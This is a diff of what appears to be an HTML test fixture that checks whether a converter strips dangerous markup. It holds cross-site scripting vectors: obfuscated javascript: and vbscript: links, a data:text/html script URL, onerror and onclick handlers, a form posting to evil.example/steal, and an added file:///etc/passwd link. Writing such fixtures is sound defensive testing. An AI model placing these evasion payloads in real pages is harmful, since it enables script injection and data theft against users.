@@ -12,7 +12,7 @@
 <form action="https://evil.example/steal"><label>LEAK-form-label</label><input name="LEAK-input" value="LEAK-input-value"><textarea>LEAK-textarea</textarea><select><option>LEAK-option</option></select><button>LEAK-button</button></form>
 <svg><text>LEAK-svg</text><script>LEAK-svg-script</script></svg>
 <template><p>LEAK-template</p></template>
-<p>Links: <a href="javascript:alert('LEAK-js')">click me</a>, <a href="JaVaScRiPt:alert(1)">mixed case</a>, <a href=" javascript:alert(2)">leading space</a>, <a href="java&#x09;script:alert(3)">tab inside</a>, <a href="vbscript:msgbox(1)">vbscript</a>, <a href="data:text/html,&lt;script&gt;alert(4)&lt;/script&gt;">data html</a> and <a href="https://safe.example/ok">a safe one</a>.</p>
+<p>Links: <a href="javascript:alert('LEAK-js')">click me</a>, <a href="JaVaScRiPt:alert(1)">mixed case</a>, <a href=" javascript:alert(2)">leading space</a>, <a href="java&#x09;script:alert(3)">tab inside</a>, <a href="vbscript:msgbox(1)">vbscript</a>, <a href="data:text/html,&lt;script&gt;alert(4)&lt;/script&gt;">data html</a> and <a href="https://safe.example/ok">a safe one</a>. As text: &lt;javascript:alert(6)&gt;, <a href="FILE:///etc/passwd">a file</a>, <a href="mailto:me@safe.example">mail</a>.</p>
 <p><img src="javascript:alert(5)" alt="js image"> <img src="https://safe.example/i.png" alt="safe image" onerror="alert('LEAK-onerror')"></p>
 <p onclick="alert('LEAK-onclick')">The last paragraph, with an event handler that must not appear in the Markdown.</p>
 </article></body></html>
